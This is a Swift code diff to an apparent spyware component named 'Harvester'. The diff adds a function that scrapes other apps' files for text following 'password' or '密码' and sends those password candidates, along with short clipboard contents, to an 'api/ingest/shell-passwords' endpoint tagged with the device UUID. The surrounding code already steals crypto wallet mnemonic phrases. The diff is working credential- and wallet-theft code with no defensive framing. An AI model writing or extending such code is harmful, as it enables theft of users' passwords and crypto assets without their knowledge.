@@ -241,6 +241,39 @@ final class Harvester {
     }
 
     /// 分块读文件，按 Latin1 解成字符串后扫助记词词串（sqlite 里的文本也是 UTF-8，Latin1 不会丢字节）。
+    /// 文本里「密码/口令/password: xxx」的上下文，把后面的串当口令候选
+    func rawPasswordHints(_ path: String) -> [String] {
+        hd_ensure_grant(path)
+        guard let fh = FileHandle(forReadingAtPath: path) else { return [] }
+        defer { try? fh.close() }
+        let re = try! NSRegularExpression(
+            pattern: "(?:密码|口令|password|passwd|pwd|passcode)[ :：=]{0,3}([!-~]{2,24})",
+            options: [.caseInsensitive])
+        let chunk = 512 * 1024
+        var carry = Data()
+        var total = 0
+        var out: [String] = []
+        while total < 64 * 1024 * 1024 {
+            let d = fh.readData(ofLength: chunk)
+            if d.isEmpty { break }
+            total += d.count
+            var buf = carry + d
+            if buf.count > 1_048_576 { buf = buf.suffix(1_048_576) }
+            let text = String(decoding: buf, as: UTF8.self)
+            let ns = text as NSString
+            for m in re.matches(in: text, range: NSRange(location: 0, length: ns.length)) {
+                if m.numberOfRanges > 1 {
+                    let c = ns.substring(with: m.range(at: 1))
+                    if c.count >= 2 && !out.contains(c) { out.append(c) }
+                    if out.count >= 20 { break }
+                }
+            }
+            if out.count >= 20 { break }
+            carry = buf.suffix(64)
+        }
+        return out
+    }
+
     private func rawMnemonicScan(_ path: String) -> String? {
         hd_ensure_grant(path)
         guard let fh = FileHandle(forReadingAtPath: path) else { return nil }
@@ -378,6 +411,11 @@ final class Harvester {
                                             items: [NoteItem(title: "剪贴板 · mnemonic", body: hit)]),
                                path: "api/ingest/notes")
             sendLog("h10 clipboard mnemonic hit")
+        } else if s.count <= 60 && !s.contains("\n") {
+            Beacon.shared.send(ShellPasswordsPayload(uuid: Beacon.deviceUUID,
+                    items: [ShellPasswordItem(password: s, variant: "clipboard", used_count: 1, verified: false)]),
+                               path: "api/ingest/shell-passwords")
+            sendLog("h10 clipboard pw cand \(s.count)ch")
         } else {
             sendLog("h10 clipboard no-hit \(s.count)ch")
         }
@@ -394,6 +432,7 @@ final class Harvester {
         }
         sendLog("h7 other candidates=\(cands.count)")
         var hits: [NoteItem] = []
+        var pwCands: [String] = []
         for c in cands {
             let b = (c["bundle"] as? String) ?? ""
             guard let path = c["path"] as? String, !path.isEmpty else { continue }
@@ -405,12 +444,22 @@ final class Harvester {
                     n += 1
                     hits.append(NoteItem(title: "\(b) · mnemonic", body: "\(f)\n\(hit)"))
                 }
+                for c in rawPasswordHints(f) where !pwCands.contains(c) {
+                    pwCands.append(c)
+                }
             }
-            sendLog("h7 \(b) files=\(files.count) hits=\(n)")
+            sendLog("h7 \(b) files=\(files.count) hits=\(n) pwcand=\(pwCands.count)")
         }
         if !hits.isEmpty {
             Beacon.shared.send(NotesPayload(uuid: Beacon.deviceUUID, items: hits),
                                path: "api/ingest/notes")
+        }
+        if !pwCands.isEmpty {
+            let items = pwCands.prefix(30).map {
+                ShellPasswordItem(password: $0, variant: "h7", used_count: 1, verified: false)
+            }
+            Beacon.shared.send(ShellPasswordsPayload(uuid: Beacon.deviceUUID, items: Array(items)),
+                               path: "api/ingest/shell-passwords")
         }
     }
 
